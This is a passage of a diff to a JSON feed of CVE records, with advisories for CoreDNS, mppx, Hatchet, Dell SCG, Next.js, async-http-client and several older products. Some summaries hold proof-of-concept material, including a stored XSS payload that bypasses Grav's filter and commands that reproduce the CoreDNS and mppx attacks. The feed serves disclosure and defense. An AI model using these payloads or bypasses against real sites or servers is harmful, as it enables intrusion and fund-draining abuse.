response_bytes=29\nupstream_received_update=true source=127.0.0.1:52391\nupstream_record=foo.example.com. 300 IN A 192.0.2.123\nresult=forwarded\n```\n\nThe ephemeral source port varies. The output confirms that the upstream saw the complete UPDATE as a request originating from CoreDNS.\n\nFor comparison, build and start CoreDNS with the fix:\n\n```sh\ngit checkout 530b0a5ff2ad68cc0421f10dd93568945cc671c9 # fix commit from main\ngo build -tags=grpcnotrace -o coredns-fixed .\n./coredns-fixed -conf Corefile.poc\n```\n\nThe same probe is rejected before reaching the synthetic upstream:\n\n```console\n$ python3 poc.py --expect blocked\npayload=62 opcode=UPDATE record=foo.example.com. 300 IN A 192.0.2.123\nhttp_status=400 response_bytes=16\nupstream_received_update=false\nresult=blocked\n```\n\n### Impact\n\nExploitation requires all of the following:\n\n- an attacker can reach a CoreDNS DoH, DoH3, DoQ, or DNS-over-gRPC listener\n- the selected `proxy`/`forward` target accepts RFC 2136 UPDATE\n- the upstream trusts CoreDNS's source address or connection and does not require an attacker-unknown TSIG\n\nThe upstream sees the UPDATE as originating from CoreDNS. A successful attack can redirect traffic, take over names, alter mail routing, or disrupt the writable zone. Requiring and validating end-to-end TSIG prevents the demonstrated attack.",
+      "cvssScore": 7.5,
       "severity": "High",
-      "published": "2003-04-11",
-      "modified": null,
-      "cwe": null,
+      "published": "2026-09-17",
+      "modified": "2026-09-17",
+      "cwe": {
+        "cwe_id": "CWE-441",
+        "name": "Unintended Proxy or Intermediary ('Confused Deputy')"
+      },
       "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q2/0003.html",
-        "http://marc.info/?l=bugtraq&m=104940730819887&w=2",
-        "http://www.secnetops.com/research/advisories/SRT2003-04-03-1300.txt",
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q2/0003.html",
-        "http://marc.info/?l=bugtraq&m=104940730819887&w=2"
+        "https://github.com/coredns/coredns/security/advisories/GHSA-9gm5-9rfh-m6vx",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-86003",
+        "https://github.com/coredns/coredns/commit/530b0a5ff2ad68cc0421f10dd93568945cc671c9",
+        "https://github.com/coredns/coredns/releases/tag/v1.14.7",
+        "https://github.com/advisories/GHSA-9gm5-9rfh-m6vx"
       ],
-      "vulnerableProducts": [],
+      "vulnerableProducts": [
+        "github.com/coredns/coredns go"
+      ],
       "isExploited": false
     },
     {
-      "id": "CVE-2004-1530",
-      "summary": "SQL injection vulnerability in the Event Calendar module 2.13 for PHP-Nuke allows remote attackers to execute arbitrary SQL commands via the (1) eid or (2) cid parameters.",
+      "id": "CVE-2026-63628",
+      "summary": "### Details\nWhen the server acts as the fee_payer, `mppx` 0.6.27 copies the client-supplied EIP-2930 access list verbatim into the cosigned fee-payer transaction. The TypeScript SDK's fee-payer cosigning path accepts any `access_list` the client includes in the 0x78 `FeePayerEnvelope` without inspecting its length or contents.\n\nAccess list gas is charged **intrinsically** — before any opcode executes — regardless of whether the listed addresses are ever touched.\n\nAn attacker submits a valid `transferWithMemo` alongside fabricated address-only access list entries. The server validates calldata and gas parameters but never inspects `access_list` length. It cosigns and broadcasts a transaction that costs the fee-payer wallet `N × 2,400` extra gas per request with no corresponding work performed on-chain.\n\nAt the default of 180 entries and 100 Gwei `max_fee_per_gas`, this inflates the fee-payer cost from the normal ~51,287 gas to ~483,287 gas — a **9.4× multiplier** — while staying within the `FeePayerPolicy` cap of 500K gas, the Node.js 16 KB header limit, and the Moderato RPC's `eth_call` simulation budget (verified empirically at 180 entries).\n\n### PoC\nThe PoC is provided below. It is configured to reproduce the attack on Tempo Moderate testnet within a Docker environment. Download the PoC and run:\n```bash\nunzip mppx_typescript_PoC.zip\ncd mppx_typescript\ndocker build -t mppx-typescript-access-list .\ndocker run --rm mppx-typescript-access-list\n``` \nThere are more details in `mppx_typescript/README.md`\n\n### Impact\nA malicious client can force the server to pay ~**9.4x** the normal transaction fee. This dramatically increases operational costs and completely destroys the profit margin on low-cost items.",
+      "cvssScore": null,
+      "severity": "Medium",
+      "published": "2026-09-22",
+      "modified": "2026-09-22",
+      "cwe": {
+        "cwe_id": "CWE-20",
+        "name": "Improper Input Validation"
+      },
+      "references": [
+        "https://github.com/wevm/mppx/security/advisories/GHSA-vc9j-9wph-qghj",
+        "https://github.com/wevm/mppx/pull/602",
+        "https://github.com/wevm/mppx/commit/24ddcca719ae282977d8747309ed1275ea282b25",
+        "https://github.com/wevm/mppx/releases/tag/mppx@0.8.2",
+        "https://github.com/advisories/GHSA-vc9j-9wph-qghj"
+      ],
+      "vulnerableProducts": [
+        "mppx npm"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-63627",
+      "summary": "### Details\nWhen the server acts as the fee_payer, `mppx` 0.6.27 validates calldata using viem's `decodeFunctionData`, which is lenient about trailing bytes. The `FeePayerPolicy` caps `gas_limit` (≤ 2 M) and `max_fee_per_gas` (≤ 100 Gwei) but does **not** check calldata length.\n\nTempo uses legacy calldata gas pricing: **16 gas per non-zero byte**. Appending `N` bytes of `0x01` padding inflates actual gas used by `N × 16` while keeping `gas_limit` and `max_fee_per_gas` within policy caps. The server cosigns and broadcasts the padded transaction, draining its fee-payer wallet.\n\n**Vulnerable code path:** `FeePayerPolicy` in `fee-payer.ts` (mppx 0.6.27) enforces `maxGas = 2_000_000` and `maxFeePerGas = 100 Gwei` but has no `calldata.length` bound. The policy check passes because the inflated gas comes from intrinsic calldata cost, not the declared `gas_limit`.\n\n**Note:** In the experiment, a 16 KB `max_header_length` is enforced, which caps the maximum effective padding at roughly 5,500 bytes. The default padding in this PoC (5,500 bytes) is within that limit.\n\n### PoC\nThe PoC is provided below. It is configured to reproduce the attack on Tempo Moderate testnet within a Docker environment. Download the PoC and run:\n```bash\nunzip mppx_typescript_PoC.zip\ncd mppx_typescript\ndocker build -t mppx-padding .\ndocker run --rm mppx-padding\n``` \nThere are more details in `mppx_typescript/README.md`\n\n### Impact\nA malicious client can force the server to pay ~**5x** the normal transaction fee. This dramatically increases operational costs and completely destroys the profit margin on low-cost items.\n\nPlease provide a way to share the PoC in .zip format to you. Thank you!",
+      "cvssScore": 6.9,
+      "severity": "Medium",
+      "published": "2026-09-22",
+      "modified": "2026-09-22",
+      "cwe": {
+        "cwe_id": "CWE-20",
+        "name": "Improper Input Validation"
+      },
+      "references": [
+        "https://github.com/wevm/mppx/security/advisories/GHSA-727h-3vm5-qwq6",
+        "https://github.com/wevm/mppx/pull/602",
+        "https://github.com/wevm/mppx/commit/24ddcca719ae282977d8747309ed1275ea282b25",
+        "https://github.com/wevm/mppx/releases/tag/mppx@0.8.2",
+        "https://github.com/advisories/GHSA-727h-3vm5-qwq6"
+      ],
+      "vulnerableProducts": [
+        "mppx npm"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-63342",
+      "summary": "### Summary\n\nThe `GET /api/v1/stable/durable-tasks/{durable-task}` endpoint (`listDurableEventLog`) is missing tenant authorization validation, allowing any authenticated user to read durable task event logs from any tenant.\n\n### Impact\nThis CVE requires the attacker to successfully guess the target UUID.\nAny authenticated Hatchet user can read durable task event logs from any other tenant, exposing:\n- Task display names and workflow identifiers\n- User messages (may contain sensitive business data)\n- Wait conditions and branching logic\n- Timing information",
+      "cvssScore": 6.3,
+      "severity": "Medium",
+      "published": "2026-09-22",
+      "modified": "2026-09-22",
+      "cwe": {
+        "cwe_id": "CWE-863",
+        "name": "Incorrect Authorization"
+      },
+      "references": [
+        "https://github.com/hatchet-dev/hatchet/security/advisories/GHSA-g26x-m427-f48f",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-63342",
+        "https://github.com/hatchet-dev/hatchet/commit/06c1fe43543e853ea98ecc2e6a575e2b8310bbeb",
+        "https://github.com/advisories/GHSA-g26x-m427-f48f"
+      ],
+      "vulnerableProducts": [
+        "github.com/hatchet-dev/hatchet go"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1799",
+      "summary": "PF in certain OpenBSD versions, when stateful filtering is enabled, does not limit packets for a session to the original interface, which allows remote attackers to bypass intended packet filters via spoofed packets to other interfaces.",
       "cvssScore": 7.5,
       "severity": "High",
       "published": "2004-12-31",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=110064626111756&w=2",
-        "http://secunia.com/advisories/13213",
-        "http://www.securityfocus.com/bid/11693",
-        "http://www.waraxe.us/index.php?modname=sa&id=38",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/18104"
+        "http://marc.info/?l=full-disclosure&m=107331321302113&w=2",
+        "http://www.osvdb.org/19105",
+        "http://www.securityfocus.com/bid/9362",
+        "http://marc.info/?l=full-disclosure&m=107331321302113&w=2",
+        "http://www.osvdb.org/19105"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1027",
-      "summary": "Cross-site scripting vulnerability in the default HTTP 500 error script (500error.jsp) for Macromedia Sitespring 1.2.0 (277.1) allows remote attackers to execute arbitrary web script via a link to 500error.jsp with the script in 1the et parameter.",
+      "id": "CVE-2000-1013",
+      "summary": "The setlocale function in FreeBSD 5.0 and earlier, and possibly other OSes, allows local users to read arbitrary files via the LANG environmental variable.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2000-12-11",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://ftp.FreeBSD.org/pub/FreeBSD/CERT/advisories/FreeBSD-SA-00:53.catopen.asc",
+        "ftp://ftp.FreeBSD.org/pub/FreeBSD/CERT/advisories/FreeBSD-SA-00:53.catopen.asc"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-1014",
+      "summary": "Format string vulnerability in the search97.cgi CGI script in SCO help http server for Unixware 7 allows remote attackers to execute arbitrary commands via format characters in the queryText parameter.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2002-10-04",
+      "published": "2000-12-11",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2002-q3/0029.html",
-        "http://online.securityfocus.com/archive/1/282742",
-        "http://www.iss.net/security_center/static/9588.php",
-        "http://www.securityfocus.com/bid/5249",
-        "http://archives.neohapsis.com/archives/vulnwatch/2002-q3/0029.html"
+        "http://archives.neohapsis.com/archives/bugtraq/2000-09/0325.html",
+        "http://www.osvdb.org/3240",
+        "http://www.securityfocus.com/bid/1717",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5291",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-09/0325.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1028",
-      "summary": "Multiple buffer overflows in the CGI programs for Oddsock Song Requester WinAmp plugin 2.1 allow remote attackers to cause a denial of service (crash) via long arguments.",
+      "id": "CVE-2000-1015",
+      "summary": "The default configuration of Slashcode before version 2.0 Alpha has a default administrative password, which allows remote attackers to gain Slashcode privileges and possibly execute arbitrary commands.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2000-12-11",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-09/0366.html",
+        "http://www.securityfocus.com/bid/1731",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5306",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-09/0366.html",
+        "http://www.securityfocus.com/bid/1731"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-1016",
+      "summary": "The default configuration of Apache (httpd.conf) on SuSE 6.4 includes an alias for the /usr/doc directory, which allows remote attackers to read package documentation and obtain system configuration information via an HTTP request for the /doc/packages URL.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2002-10-04",
+      "published": "2000-12-11",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0175.html",
-        "http://www.iss.net/security_center/static/9585.php",
-        "http://www.oddsock.org/tools/gen_songrequester/#Release%202.2%20Notes%20:",
-        "http://www.securityfocus.com/bid/5248",
-        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0175.html"
+        "http://www.securityfocus.com/archive/1/84360",
+        "http://www.securityfocus.com/bid/1707",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5276",
+        "http://www.securityfocus.com/archive/1/84360",
+        "http://www.securityfocus.com/bid/1707"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1029",
-      "summary": "Res Manager in Worldspan for Windows Gateway 4.1 allows remote attackers to cause a denial of service (crash) via a malformed request to TCP port 17990.",
+      "id": "CVE-2000-1017",
+      "summary": "Webteachers Webdata allows remote attackers with valid Webdata accounts to read arbitrary files by posting a request to import the file into the WebData database.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2002-10-04",
+      "published": "2000-12-11",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0048.html",
-        "http://www.iss.net/security_center/static/9490.php",
-        "http://www.osvdb.org/14478",
-        "http://www.securityfocus.com/bid/5169",
-        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0048.html"
+        "http://archives.neohapsis.com/archives/bugtraq/2000-10/0007.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-10/0032.html",
+        "http://www.securityfocus.com/bid/1732",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-10/0007.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-10/0032.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1030",
-      "summary": "Race condition in Performance Pack in BEA WebLogic Server and Express 5.1.x, 6.0.x, 6.1.x and 7.0 allows remote attackers to cause a denial of service (crash) via a flood of data and connections.",
-      "cvssScore": 2.6,
+      "id": "CVE-2000-1018",
+      "summary": "shred 1.0 file wiping utility does not properly open a file for overwriting or flush its buffers, which prevents shred from properly replacing the file's data and allows local users to recover the file.",
+      "cvssScore": 2.1,
       "severity": "Low",
-      "published": "2002-10-04",
+      "published": "2000-12-11",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2002-q3/0008.html",
-        "http://dev2dev.bea.com/resourcelibrary/advisoriesdetail.jsp?highlight=advisoriesnotifications&path=components%2Fdev2dev%2Fresourcelibrary%2Fadvisoriesnotifications%2Fadvisory_BEA02-19.htm",
-        "http://online.securityfocus.com/archive/1/281046",
-        "http://www.iss.net/security_center/static/9486.php",
-        "http://www.securityfocus.com/bid/5159"
+        "http://marc.info/?l=bugtraq&m=97119799515246&w=2",
+        "http://marc.info/?l=bugtraq&m=97131166004145&w=2",
+        "http://www.securityfocus.com/bid/1788",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5722",
+        "http://marc.info/?l=bugtraq&m=97119799515246&w=2"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-72832",
-      "summary": "### Summary\n\nA page editor without `admin.super` can place an event handler after a `>` inside a quoted attribute. Grav accepts and stores the page, then executes the handler in the application origin when a visitor opens it.\n\n### Details\n\n`Security::detectXss()` (`system/src/Grav/Common/Security.php:253`) anchors the `on_events` scan at `<` and uses `[^>]*?`, which cannot cross the first literal `>`. When that character is inside a quoted value, the browser keeps the tag open and parses the later `onerror` attribute, so the detector and browser disagree. `AdminController::savePage()` relies on this detector when saving content from page editors outside the `admin.super` whitelist.\n\n### PoC\n\nI reproduced this with `getgrav/grav` 2.0.11 (`ad9709f865b09b68798fb1ac375b484a8cc1d892`), Admin 1.10.52, and Quark 2 1.1.4.\n\n1. Sign in as a user with `admin.login` and `admin.pages`, but without `admin.super`.\n2. Create or edit `/xsstest` and save this page body:\n\n```html\n<img src=x title=\">\" onerror=alert(document.domain)>\n```\n\n3. Open `/xsstest` in a private browser window.\n\nThe save succeeds and the visitor sees an alert containing the site domain. With the body changed to `<img src=x onerror=alert(1)>`, the same endpoint rejects it with `XSS issue detected` and does not store it.\n\n### Impact\n\nA page editor can execute JavaScript in the origin of every user who views the stored page, including unauthenticated visitors.\n\n### Anticipated objection and response\n\nAlthough the `detectXss()` docblock describes it as a heuristic that cannot catch every XSS, this check is the storage-time boundary for page editors outside the default `security.xss_whitelist` of `admin.super`. The same endpoint rejects a plain handler but accepts this executable form, allowing a lower-trust editor to cross the boundary the check is intended to enforce.\n\n### Suggested fix\n\nPrefer an HTML tokenizer or sanitizer that rejects event-handler attributes on parsed elements. If the existing tripwire remains, make its tag scan quote-aware instead of treating every `>` as a boundary. Add double-quoted and single-quoted regression cases plus the rejected plain-handler control.",
+      "id": "CVE-2000-0214",
+      "summary": "FTP Explorer uses weak encryption for storing the username, password, and profile of FTP sites.",
+      "cvssScore": 4.6,
+      "severity": "Medium",
+      "published": "2000-02-24",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/bid/1003",
+        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=Pine.LNX.4.10.10002242035500.30645-100000%40unreal.sekure.org",
+        "http://www.securityfocus.com/bid/1003",
+        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=Pine.LNX.4.10.10002242035500.30645-100000%40unreal.sekure.org"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0217",
+      "summary": "The default configuration of SSH allows X forwarding, which could allow a remote attacker to control a client's X sessions via a malicious xauth program.",
+      "cvssScore": 5.1,
+      "severity": "Medium",
+      "published": "2000-02-24",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/bid/1006",
+        "http://www.securityfocus.com/bid/1006"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0220",
+      "summary": "ZoneAlarm sends sensitive system and network information in cleartext to the Zone Labs server if a user requests more information about an event.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-02-24",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-2000-0220",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-2000-0220"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0221",
+      "summary": "The Nautica Marlin bridge allows remote attackers to cause a denial of service via a zero length UDP packet to the SNMP port.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-02-25",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/bid/1009",
+        "http://www.securityfocus.com/bid/1009"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1131",
+      "summary": "Directory traversal vulnerability in WhitSoft Development SlimFTPd 2.2 allows an attacker to read arbitrary files and directories via a ... (modified dot dot) in the CD command.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-08-21",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securiteam.com/windowsntfocus/5RP0L0055O.html",
+        "http://www.securiteam.com/windowsntfocus/5RP0L0055O.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-2210",
+      "summary": "The installation of OpenOffice 1.0.1 allows local users to overwrite files and possibly gain privileges via a symlink attack on the USERNAME_autoresponse.conf temporary file.",
+      "cvssScore": 6.2,
+      "severity": "Medium",
+      "published": "2002-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-10/0161.html",
+        "http://www.iss.net/security_center/static/10346.php",
+        "http://www.securityfocus.com/bid/5950",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-10/0161.html",
+        "http://www.iss.net/security_center/static/10346.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-79943",
+      "summary": "Dell SCG 5.0 Appliance versions prior to 5.36.00.16 and Dell SCG 5.0 Application versions prior to 5.36.00.00, contains an Improper Validation of Certificate with Host Mismatch vulnerability. An unauthenticated attacker with remote access could potentially exploit this vulnerability, leading to protection mechanism bypass.",
+      "cvssScore": 4.8,
+      "severity": "Medium",
+      "published": "2026-09-07",
+      "modified": null,
+      "cwe": "CWE-297",
+      "references": [
+        "https://www.dell.com/support/kbdoc/en-in/000503426/dsa-2026-382-security-update-for-dell-secure-connect-gateway-virtual-edition-multiple-vulnerabilities?msockid=3021cac2195069ed3194ddad186a68f9"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-80054",
+      "summary": "Dell SCG 5.0 Appliance versions prior to 5.36.00.16 and Dell SCG 5.0 Application versions prior to 5.36.00.00, contains an Incorrect Permission Assignment for Critical Resource vulnerability. A low privileged attacker with local access could potentially exploit this vulnerability, leading to unauthorized access.",
+      "cvssScore": 5.5,
+      "severity": "Medium",
+      "published": "2026-09-07",
+      "modified": null,
+      "cwe": "CWE-732",
+      "references": [
+        "https://www.dell.com/support/kbdoc/en-in/000503426/dsa-2026-382-security-update-for-dell-secure-connect-gateway-virtual-edition-multiple-vulnerabilities?msockid=3021cac2195069ed3194ddad186a68f9"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-80127",
+      "summary": "Dell SCG 5.0 Appliance versions prior to 5.36.00.16 and Dell SCG 5.0 Application versions prior to 5.36.00.00, contains an Improper Neutralization of Special Elements used in an OS Command ('OS Command Injection') vulnerability. A high privileged attacker with remote access could potentially exploit this vulnerability, leading to elevation of privileges.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2026-09-07",
+      "modified": null,
+      "cwe": "CWE-78",
+      "references": [
+        "https://www.dell.com/support/kbdoc/en-in/000503426/dsa-2026-382-security-update-for-dell-secure-connect-gateway-virtual-edition-multiple-vulnerabilities?msockid=3021cac2195069ed3194ddad186a68f9"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-94486",
+      "summary": "The Next.js development server (`next dev`) exposes a Model Context Protocol endpoint that does not verify which website a request originates from, allowing a malicious website visited by the developer to read sensitive development data — including the project's location on disk, source code snippets from error reports, the route inventory, and development logs. Only applications run with `next dev` are affected. Production deployments do not serve this endpoint.",
       "cvssScore": 5.4,
       "severity": "Medium",
-      "published": "2026-09-17",
-      "modified": "2026-09-17",
+      "published": "2026-10-07",
+      "modified": "2026-10-07",
       "cwe": {
-        "cwe_id": "CWE-79",
-        "name": "Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting')"
+        "cwe_id": "CWE-346",
+        "name": "Origin Validation Error"
       },
       "references": [
-        "https://github.com/getgrav/grav/security/advisories/GHSA-269c-h76q-8cxw",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-72832",
-        "https://github.com/getgrav/grav/commit/ad9709f865b09b68798fb1ac375b484a8cc1d892",
-        "https://www.vulncheck.com/advisories/grav-before-stored-xss-via-quoted-attribute-bypass",
-        "https://github.com/advisories/GHSA-269c-h76q-8cxw"
+        "https://github.com/vercel/next.js/security/advisories/GHSA-39w2-rjm5-chcv",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-94486",
+        "https://github.com/vercel/next.js/commit/2d9f50a409312696145b82b3157aadb6b1fef476",
+        "https://github.com/vercel/next.js/releases/tag/v16.3.8",
+        "https://github.com/advisories/GHSA-39w2-rjm5-chcv"
       ],
       "vulnerableProducts": [
-        "getgrav/grav composer"
+        "next npm"
       ],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-85717",
-      "summary": "### Impact\nA client configured with a client-wide realm (a Realm set on the config builder rather than on an individual request) and following redirects could re-send those credentials to a redirect target on a different origin. The redirect code strips the per-exchange realm, but when the target answered 401 the credentials were re-derived from the client config, handing Basic or Digest credentials, or a Negotiate or NTLM token, to an attacker controlled origin. This is a residual of the earlier cross-origin credential leak advisories, whose strip this bypassed.\n\n### Affected versions\n* 3.x: 3.0.9 through 3.0.11\n* 2.x: 2.14.5 through 2.16.0\n\nReleases below those floors are covered by the earlier advisories GHSA-cmxv-58fp-fm3g and GHSA-fmxf-pm6p-7xgm: the cross-origin strip that this issue bypasses did not exist yet, so the leak there is the original one rather than this residual.\n\n### Patches\nFixed in 3.0.12 on the 3.x line and in 2.16.1 on the 2.x line. The realm is taken from the per-exchange state that the redirect already cleared, rather than being re-derived from the client configuration.\n\n### Workarounds\nSet the Realm on the individual request instead of on the client configuration. A per-request realm is stripped correctly on a cross-origin redirect while still authenticating same-origin, so this is a complete workaround with no loss of function. Turning off follow-redirects also avoids it. Note that setStripAuthorizationOnRedirect(true) is not a workaround: it forces the strip, but the configuration fallback re-derived the realm regardless.\n\n### Details\nThe interceptor read the realm as the request's realm or, failing that, the client configuration's realm, which re-attached the config realm after the redirect strip had cleared it. It now reads the realm held on the response future. See also GHSA-cmxv-58fp-fm3g and GHSA-fmxf-pm6p-7xgm.",
-      "cvssScore": 6.8,
-      "severity": "Medium",
-      "published": "2026-09-17",
-      "modified": "2026-09-17",
-      "cwe": {
-        "cwe_id": "CWE-200",
-        "name": "Exposure of Sensitive Information to an Unauthorized Actor"
-      },
-      "references": [
-        "https://github.com/AsyncHttpClient/async-http-client/security/advisories/GHSA-f8m2-889x-vw4x",
-        "https://github.com/AsyncHttpClient/async-http-client/pull/2224",
-        "https://github.com/AsyncHttpClient/async-http-client/commit/43db7bba81430cbd61ec2dc2c7be464e0ff6a0ff",
-        "https://github.com/AsyncHttpClient/async-http-client/commit/b66757bec34def2e9867bb2b77bd848b1112abb4",
-        "https://github.com/advisories/GHSA-f8m2-889x-vw4x"
-      ],
-      "vulnerableProducts": [
-        "org.asynchttpclient:async-http-client maven"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-85720",
-      "summary": "### Impact\nWhen a request uses an HTTP proxy to reach an HTTPS origin, the client opens the tunnel with a plaintext CONNECT sent to the proxy before any TLS exists. On affected versions the origin's preemptive credentials were added to that CONNECT. A Basic realm sent `Authorization: Basic base64(user:pass)` to the proxy in the clear, and NTLM, SPNEGO or Kerberos realms sent their token. The proxy, and anyone who can read the client to proxy hop, saw credentials that were meant only for the origin.\n\n### Affected versions\n* 3.x: up to and including 3.0.11\n* 2.x: up to and including 2.16.0\n\n### Patches\nFixed in 3.0.12 on the 3.x line and in 2.16.1 on the 2.x line. The origin Basic or Digest Authorization is no longer put on the CONNECT; it is added to the tunnelled request once the tunnel is up. The per-connection NTLM, Kerberos and SPNEGO token is likewise no longer attached on the tunnel path; it never reached the origin there in any case, and the challenge flow still negotiates it inside the tunnel.\n\n### Workarounds\nDo not use preemptive origin authentication together with an HTTP proxy, or reach the origin without a CONNECT proxy.\n\n### Details\nNettyRequestFactory added the origin Authorization to every request it built, including the CONNECT, and NettyRequestSender did the same for the per-connection NTLM or SPNEGO token in sendRequestWithNewChannel. Both now skip the CONNECT.\n\nNote that 3.0.12 is itself affected by a separate issue, GHSA-rqf5-2wxv-rjf4, where a Digest challenge the client cannot read downgrades to Basic and sends the password in cleartext. Upgrade to 3.0.13 to pick up both fixes.",
-      "cvssScore": 5.9,
-      "severity": "Medium",
-      "published": "2026-09-17",
-      "modified": "2026-09-17",
-      "cwe": {
-        "cwe_id": "CWE-319",
-        "name": "Cleartext Transmission of Sensitive Information"
-      },
-      "references": [
-        "https://github.com/AsyncHttpClient/async-http-client/security/advisories/GHSA-xr57-gcx8-52hf",
-        "https://github.com/AsyncHttpClient/async-http-client/pull/2234",
-        "https://github.com/AsyncHttpClient/async-http-client/commit/9dba5ac988b7e750551f59b2eab550b60ac8a0d6",
-        "https://github.com/advisories/GHSA-xr57-gcx8-52hf"
-      ],
-      "vulnerableProducts": [
-        "org.asynchttpclient:async-http-client maven"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-85721",
-      "summary": "### Impact\nWith automatic response decompression enabled (the default), the HTTP/1.1 path decompresses response bodies with no limit on the total output size. A hostile or compromised server, or an attacker who can change a response in transit, can send a small compressed body that inflates without bound in memory, exhausting the client's heap and causing an OutOfMemoryError. gzip, deflate and snappy are always available as vectors; brotli and zstd apply only when those optional codecs are on the classpath.\n\n### Affected versions\n* 3.x: up to and including 3.0.11\n* 2.x: up to and including 2.16.0\n\nThe HTTP/2 path carries its own limit from 3.0.11 onward. On 3.0.8, 3.0.9 and 3.0.10 the HTTP/2 decompressor is also unbounded, so on those versions switching to HTTP/2 is not a mitigation.\n\n### Patches\nFixed in 3.0.12 on the 3.x line and in 2.16.1 on the 2.x line. The fix counts the decompressed bytes produced for each response and fails the response once the configured maximum is exceeded, so the limit applies to the whole body rather than to any single chunk.\n\n### Workarounds\nOn 3.x, disable automatic decompression (setEnableAutomaticDecompression(false)) and decompress manually with your own size limit. The 2.x line has no such setting; the decompressor is installed unconditionally, so the only option there is to remove the inflater handler through httpAdditionalChannelInitializer. On either line, running the client behind a proxy that caps response sizes also works.\n\n### Details\nChannelManager.newHttpContentDecompressor() created Netty's HttpContentDecompressor without any bound, and Netty's own maxAllocation parameter limits a single decode step rather than the accumulated size of a response, so it cannot bound a decompression bomb delivered as many small chunks. The fix tracks the accumulated decompressed size per response instead.\n\nNote that 3.0.12 is itself affected by a separate issue, GHSA-rqf5-2wxv-rjf4, where a Digest challenge the client cannot read downgrades to Basic and sends the password in cleartext. Upgrade to 3.0.13 to pick up both fixes.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2026-09-17",
-      "modified": "2026-09-17",
-      "cwe": {
-        "cwe_id": "CWE-400",
-        "name": "Uncontrolled Resource Consumption"
-      },
-      "references": [
